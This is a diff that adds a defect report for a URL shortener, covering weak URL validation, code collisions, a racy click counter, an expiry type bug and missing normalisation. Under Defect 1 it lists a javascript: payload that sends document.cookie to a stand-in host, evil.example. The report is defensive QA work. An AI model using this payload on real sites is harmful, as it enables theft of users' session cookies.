@@ -1,0 +1,25 @@
+DEFECT 1 - URL validation is a substring guess, not a parse
+   isValidUrl("javascript:alert(document.cookie)") = true
+   isValidUrl("javascript:fetch('https://evil.example/'+document.cookie)") = true
+   isValidUrl("http://localhost:3000/admin") = false
+   isValidUrl("https://intranet/reports") = false
+   isValidUrl("ftp://files.example.com/x") = true
+   -> javascript: payloads PASS (stored redirect target an attacker controls),
+      while legitimate dot-free hosts FAIL. The check never parses the scheme.
+
+DEFECT 2 - short codes collide, and nothing checks for it
+   200000 generated codes -> 6 collisions, 199994 unique
+   sample codes: zmwgwm, 7qv8yd, 0av51d, yrlbu8, bfekw2, y1zixb
+   code length distribution: 6 chars x200000
+   -> createLink never queries for an existing code, so a collision silently overwrites a link.
+
+DEFECT 3 - click counter loses updates under concurrency (read-modify-write)
+   50 concurrent redirects -> clicks recorded = 1 (expected 50)
+
+DEFECT 4 - expiry comparison mixes types
+   expired link (2020) returns status 410 (expected 410)
+   same date as an ISO string returns status 302 (expected 410)
+
+DEFECT 5 - no normalisation or length cap
+   isValidUrl("HTTP://Example.COM/") = true (stored verbatim, duplicates every variant)
+   isValidUrl("a".repeat(50000) + ".com") = true (no maximum length)
